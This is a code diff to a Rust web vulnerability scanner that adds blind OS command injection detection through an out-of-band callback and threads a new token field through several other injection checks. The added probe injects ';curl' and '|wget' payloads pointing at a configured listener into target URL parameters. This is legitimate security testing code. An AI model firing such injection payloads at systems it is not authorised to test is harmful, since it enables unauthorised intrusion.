@@ -1,4 +1,4 @@
-use super::*;
+﻿use super::*;
 
 pub(super) async fn check_cmd_injection(
     client: &Client,
@@ -6,6 +6,7 @@ pub(super) async fn check_cmd_injection(
     crawled_urls: &[Url],
     rule: &Rule,
     max_body_bytes: usize,
+    oob_base_url: Option<&str>,
 ) -> Vec<ScanFinding> {
     let mut findings = Vec::new();
 
@@ -156,6 +157,47 @@ pub(super) async fn check_cmd_injection(
                             Some(format!("HTTP {status}\n\n{}", sample(&body, 1000)));
                     }
                     break 'outer;
+                }
+            }
+        }
+    }
+
+    // Blind command injection via out-of-band callback: only tried when the
+    // in-band echo/id probes above found nothing (purely additive) and a
+    // self-hosted OOB listener is configured. A command that actually
+    // executes but never returns output in-band (a backgrounded process, a
+    // sink that discards stdout) is invisible to the checks above but will
+    // still make the outbound curl/wget request if the target is really
+    // vulnerable. Capped to the first 10 cases x 2 payloads to bound the
+    // extra request volume.
+    if findings.is_empty() {
+        if let Some(oob_base) = oob_base_url {
+            'oob: for (url, orig_pairs, probe_key) in cases.iter().take(10) {
+                let oob_payloads = [
+                    format!(";curl {oob_base}/oob/cb/{{token}}"),
+                    format!("|wget -qO- {oob_base}/oob/cb/{{token}}"),
+                ];
+                for template in &oob_payloads {
+                    let token = crate::oob::generate_oob_token();
+                    let payload = template.replace("{token}", &token);
+                    let probe_url = build_probe_url(url, orig_pairs, probe_key, &payload);
+                    if client.get(probe_url.clone()).send().await.is_err() {
+                        continue;
+                    }
+                    let mut pending = finding(
+                        rule,
+                        &probe_url,
+                        Some(probe_key.clone()),
+                        "active probe (OOB pending)",
+                        format!(
+                            "Blind OS command injection probe: '{probe_key}' was set to a curl/wget payload targeting an out-of-band listener, awaiting confirmation."
+                        ),
+                    );
+                    pending.oob_token = Some(token);
+                    findings.push(pending);
+                    if findings.len() >= 10 {
+                        break 'oob;
+                    }
                 }
             }
         }
@@ -615,6 +657,7 @@ pub(super) async fn check_nosql_inject(
         for sig in error_sigs {
             if body_lower.contains(sig) {
                 findings.push(ScanFinding {
+                    oob_token: None,
                     id: rule.id.clone(),
                     title: rule.title.clone(),
                     severity: rule.severity.clone(),
@@ -639,6 +682,7 @@ pub(super) async fn check_nosql_inject(
 
         if bl_status >= 400 && status == 200 && body_str.len() > 200 {
             findings.push(ScanFinding {
+                oob_token: None,
                 id: rule.id.clone(),
                 title: rule.title.clone(),
                 severity: rule.severity.clone(),
@@ -716,6 +760,7 @@ pub(super) async fn check_crlf_inject(
                     && hval.to_str().unwrap_or("").contains(sentinel_val)
                 {
                     findings.push(ScanFinding {
+                        oob_token: None,
                         id: rule.id.clone(),
                         title: rule.title.clone(),
                         severity: rule.severity.clone(),
@@ -792,6 +837,7 @@ pub(super) async fn check_host_header_inject(
 
             if let Some(loc) = location.as_deref().filter(|l| l.contains(fake_host)) {
                 findings.push(ScanFinding {
+                    oob_token: None,
                     id: rule.id.clone(),
                     title: rule.title.clone(),
                     severity: rule.severity.clone(),
@@ -820,6 +866,7 @@ pub(super) async fn check_host_header_inject(
                 let start = idx.saturating_sub(30);
                 let end = (idx + 100).min(body_str.len());
                 findings.push(ScanFinding {
+                    oob_token: None,
                     id: rule.id.clone(),
                     title: rule.title.clone(),
                     severity: rule.severity.clone(),
@@ -906,6 +953,7 @@ pub(super) async fn check_ssi_inject(
                     let start = idx.saturating_sub(20);
                     let end = (idx + 80).min(body.len());
                     findings.push(ScanFinding {
+                        oob_token: None,
                         id: rule.id.clone(),
                         title: rule.title.clone(),
                         severity: rule.severity.clone(),
@@ -1001,6 +1049,7 @@ pub(super) async fn check_ldap_inject(
                     let start = idx.saturating_sub(30);
                     let end = (idx + 120).min(body.len());
                     findings.push(ScanFinding {
+                        oob_token: None,
                         id: rule.id.clone(),
                         title: rule.title.clone(),
                         severity: rule.severity.clone(),
@@ -1091,6 +1140,7 @@ pub(super) async fn check_el_inject(
                 let start = idx.saturating_sub(40);
                 let end = (idx + 80).min(body.len());
                 findings.push(ScanFinding {
+                    oob_token: None,
                     id: rule.id.clone(),
                     title: rule.title.clone(),
                     severity: rule.severity.clone(),
@@ -1166,6 +1216,7 @@ pub(super) async fn check_prototype_pollution(
 
             if body.contains(marker) {
                 findings.push(ScanFinding {
+                    oob_token: None,
                     id: rule.id.clone(),
                     title: rule.title.clone(),
                     severity: rule.severity.clone(),
@@ -1212,6 +1263,7 @@ pub(super) async fn check_prototype_pollution(
                     continue;
                 }
                 findings.push(ScanFinding {
+                    oob_token: None,
                     id: rule.id.clone(),
                     title: rule.title.clone(),
                     severity: rule.severity.clone(),
